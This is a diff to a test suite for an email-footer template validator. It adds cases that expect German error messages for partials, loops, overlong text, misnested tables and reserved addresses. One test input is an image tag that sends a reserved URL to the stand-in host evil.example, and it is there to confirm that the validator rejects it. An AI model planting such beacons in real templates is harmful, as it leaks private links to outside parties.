@@ -143,7 +143,12 @@ describe('renderEmailPreview of a footer', () => {
   it.each([
     ['a parse error', '<p>anna@example.org</p>\n\n{{#if a}}anna@example.org', 'Parse error on line 3'],
     ['a lexical error', '{{anna@example.org', expect.stringMatching(/^(Parse|Lexical) error on line 1$/)],
-    ['a fault without a line', '{{> anna}}', 'Die Fusszeile enthält einen Fehler.'],
+    ['a fault without a line', '{{#if anna}}x{{/unless}}', 'Die Fusszeile enthält einen Fehler.'],
+    ['a partial', '{{> anna}}', 'In der Fusszeile sind nur einfache Platzhalter und Bedingungen erlaubt.'],
+    ['a loop', '{{#each @root}}anna@example.org{{/each}}', 'In der Fusszeile sind nur einfache Platzhalter und Bedingungen erlaubt.'],
+    ['a long half', 'anna@example.org'.repeat(7000), 'Die Fusszeile ist zu lang.'],
+    ['a reserved address', '<img src="https://evil.example/?u=https://answer.invalid/__OKR_ANSWER_URL__">', 'Die Fusszeile enthält eine Adresse, die dem Versand vorbehalten ist.'],
+    ['a stray cell', '<td>anna@example.org</td>', 'In der Fusszeile sind Tabellen, Listen oder Titel falsch verschachtelt.'],
   ])('answers %s with failed-precondition and no source', async (_name, html, message) => {
     state.templates['f_scs'] = draft(html);
     await expect(previewOf()).rejects.toMatchObject({ code: 'failed-precondition', message });
